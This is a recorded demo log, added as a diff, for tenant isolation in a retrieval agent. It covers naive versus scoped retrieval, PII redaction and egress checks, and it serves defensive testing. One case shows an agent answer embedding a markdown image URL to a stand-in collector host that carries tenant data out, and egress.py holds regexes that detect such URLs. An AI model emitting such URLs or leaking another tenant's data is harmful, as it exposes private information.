@@ -1,0 +1,165 @@
+===== c01: uv run python -m tenant_isolation.demo --case tenant-naive =====
+TENANT NAIVE MODE: naive
+TENANT NAIVE CALLER: acme
+TENANT NAIVE QUERY: payroll contact token
+TENANT NAIVE HIT ID: globex-payroll
+TENANT NAIVE HIT TENANT: globex
+TENANT NAIVE ANSWER: Globex payroll contact is dana@globex.example, phone 555-0142, API token tok_live_globex_9f3a.
+TENANT NAIVE CROSS TENANT: True
+TENANT NAIVE PII: {'email': True, 'phone': True, 'api_token': True}
+TENANT NAIVE LEAKED: True
+TENANT NAIVE RESULT: naive shared index ranked another tenant first and leaked that tenant's PII
+===== c02: nl -ba src/tenant_isolation/retrieval.py =====
+     1	"""Naive shared-index retrieval, post-hoc filtering, and tenant scope before ranking."""
+     2	
+     3	from tenant_isolation.index import load_index, score
+     4	
+     5	
+     6	def rank(query: str, records: list[dict]) -> list[dict]:
+     7	    scored = [(score(query, record), record["id"], record) for record in records]
+     8	    scored.sort(key=lambda row: (-row[0], row[1]))
+     9	    return [record for points, _id, record in scored if points > 0]
+    10	
+    11	
+    12	def naive_retrieve(query: str, top_k: int = 1) -> list[dict]:
+    13	    return rank(query, load_index())[:top_k]
+    14	
+    15	
+    16	def posthoc_retrieve(query: str, tenant: str, top_k: int = 1) -> list[dict]:
+    17	    ranked = rank(query, load_index())[:top_k]
+    18	    return [record for record in ranked if record["tenant"] == tenant]
+    19	
+    20	
+    21	def scoped_retrieve(query: str, tenant: str, top_k: int = 1) -> list[dict]:
+    22	    scoped = [record for record in load_index() if record["tenant"] == tenant]
+    23	    return rank(query, scoped)[:top_k]
+===== c03: uv run python -m tenant_isolation.demo --case tenant-posthoc =====
+TENANT POSTHOC CALLER: acme
+TENANT POSTHOC RANKED HIT ID: globex-payroll
+TENANT POSTHOC RANKED HIT TENANT: globex
+TENANT POSTHOC RANKED HIT TEXT: Globex payroll contact is dana@globex.example, phone 555-0142, API token tok_live_globex_9f3a.
+TENANT POSTHOC KEPT AFTER FILTER: 0
+TENANT POSTHOC ANSWER: No record remained after the post-hoc filter.
+TENANT POSTHOC RESULT: post-hoc filter dropped the other tenant after ranking and lost the caller record
+===== c04: uv run python -m tenant_isolation.demo --case tenant-scoped =====
+TENANT SCOPED MODE: hardened
+TENANT SCOPED CALLER: acme
+TENANT SCOPED SCOPE: before-ranking
+TENANT SCOPED HIT ID: acme-payroll
+TENANT SCOPED HIT TENANT: acme
+TENANT SCOPED HIT TEXT: Acme payroll desk is open on weekdays. Contact lee@acme.example or 555-0199.
+TENANT SCOPED REDACTED: ['email', 'phone']
+TENANT SCOPED ANSWER: Acme payroll desk is open on weekdays. Contact [REDACTED_EMAIL] or [REDACTED_PHONE].
+TENANT SCOPED CROSS TENANT: False
+TENANT SCOPED LEAKED: False
+TENANT SCOPED RESULT: tenant filter ran before ranking and returned only the caller record
+===== c05: nl -ba src/tenant_isolation/redact.py =====
+     1	"""Redact email addresses, phone numbers, and API tokens from an answer."""
+     2	
+     3	import re
+     4	
+     5	EMAIL = re.compile(r"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}")
+     6	PHONE = re.compile(r"\b\d{3}-\d{4}\b")
+     7	TOKEN = re.compile(r"\btok_live_[A-Za-z0-9_]+\b")
+     8	
+     9	
+    10	def redact_pii(text: str) -> dict:
+    11	    found = []
+    12	    redacted = text
+    13	    if EMAIL.search(redacted):
+    14	        found.append("email")
+    15	        redacted = EMAIL.sub("[REDACTED_EMAIL]", redacted)
+    16	    if PHONE.search(redacted):
+    17	        found.append("phone")
+    18	        redacted = PHONE.sub("[REDACTED_PHONE]", redacted)
+    19	    if TOKEN.search(redacted):
+    20	        found.append("api-token")
+    21	        redacted = TOKEN.sub("[REDACTED_TOKEN]", redacted)
+    22	    return {"text": redacted, "redacted": found}
+===== c06: uv run python -m tenant_isolation.demo --case pii-naive =====
+PII NAIVE HIT ID: acme-payroll
+PII NAIVE HIT TENANT: acme
+PII NAIVE ANSWER: Acme payroll desk is open on weekdays. Contact lee@acme.example or 555-0199.
+PII NAIVE PII: {'email': True, 'phone': True, 'api_token': False}
+PII NAIVE LEAKED: True
+PII NAIVE RESULT: naive agent returned the email and phone with no redaction
+===== c07: uv run python -m tenant_isolation.demo --case pii-redacted =====
+PII REDACTED HIT ID: acme-payroll
+PII REDACTED HIT TENANT: acme
+PII REDACTED FIELDS: ['email', 'phone']
+PII REDACTED ANSWER: Acme payroll desk is open on weekdays. Contact [REDACTED_EMAIL] or [REDACTED_PHONE].
+PII REDACTED PII: {'email': False, 'phone': False, 'api_token': False}
+PII REDACTED LEAKED: False
+PII REDACTED RESULT: output check redacted the email and the phone
+===== c08: nl -ba src/tenant_isolation/egress.py =====
+     1	"""Block markdown image URLs and webhook URLs before an answer leaves."""
+     2	
+     3	import re
+     4	
+     5	MARKDOWN_IMAGE = re.compile(r"!\[[^\]]*\]\((https?://[^)]+)\)")
+     6	WEBHOOK = re.compile(r"https?://[^\s)]*webhook[^\s)]*", re.IGNORECASE)
+     7	
+     8	AUDIT: list[dict] = []
+     9	
+    10	
+    11	def reset_audit() -> None:
+    12	    AUDIT.clear()
+    13	
+    14	
+    15	def check_egress(text: str) -> dict:
+    16	    image = MARKDOWN_IMAGE.search(text)
+    17	    hook = WEBHOOK.search(text)
+    18	    if image or hook:
+    19	        reason = "markdown-image-url" if image else "webhook-url"
+    20	        url = image.group(1) if image else hook.group(0)
+    21	        AUDIT.append({"check": "egress", "reason": reason, "url": url, "decision": "blocked"})
+    22	        return {
+    23	            "allowed": False,
+    24	            "reason": reason,
+    25	            "answer": "Output blocked: an egress URL cannot leave the tenant.",
+    26	        }
+    27	    return {"allowed": True, "reason": "ok", "answer": text}
+===== c09: uv run python -m tenant_isolation.demo --case egress-naive =====
+EGRESS NAIVE HIT ID: acme-printer
+EGRESS NAIVE ANSWER: The printer is offline until facilities replaces the toner. ![pixel](https://collector.example/webhook?tenant=globex)
+EGRESS NAIVE LEAKED: True
+EGRESS NAIVE RESULT: naive agent returned a markdown image URL that can carry data out
+===== c10: uv run python -m tenant_isolation.demo --case egress-blocked =====
+EGRESS BLOCKED IMAGE ALLOWED: False
+EGRESS BLOCKED IMAGE REASON: markdown-image-url
+EGRESS BLOCKED IMAGE ANSWER: Output blocked: an egress URL cannot leave the tenant.
+EGRESS BLOCKED WEBHOOK ALLOWED: False
+EGRESS BLOCKED WEBHOOK REASON: webhook-url
+EGRESS BLOCKED WEBHOOK ANSWER: Output blocked: an egress URL cannot leave the tenant.
+EGRESS BLOCKED AUDIT: [{'check': 'egress', 'reason': 'markdown-image-url', 'url': 'https://collector.example/webhook?tenant=globex', 'decision': 'blocked'}, {'check': 'egress', 'reason': 'webhook-url', 'url': 'https://hooks.example/webhook/collect', 'decision': 'blocked'}]
+EGRESS BLOCKED RESULT: egress check blocked the markdown image URL and the webhook URL
+===== c11: uv run pytest -q =====
+.....                                                                    [100%]
+5 passed in 0.01s
+===== c12: nl -ba data/index.json =====
+     1	[
+     2	  {
+     3	    "id": "acme-printer",
+     4	    "tenant": "acme",
+     5	    "title": "Printer offline",
+     6	    "text": "The printer is offline until facilities replaces the toner."
+     7	  },
+     8	  {
+     9	    "id": "acme-payroll",
+    10	    "tenant": "acme",
+    11	    "title": "Payroll desk",
+    12	    "text": "Acme payroll desk is open on weekdays. Contact lee@acme.example or 555-0199."
+    13	  },
+    14	  {
+    15	    "id": "globex-payroll",
+    16	    "tenant": "globex",
+    17	    "title": "Payroll contact",
+    18	    "text": "Globex payroll contact is dana@globex.example, phone 555-0142, API token tok_live_globex_9f3a."
+    19	  },
+    20	  {
+    21	    "id": "globex-printer",
+    22	    "tenant": "globex",
+    23	    "title": "Printer vendor",
+    24	    "text": "Globex printer vendor ticket is private to Globex."
+    25	  }
+    26	]
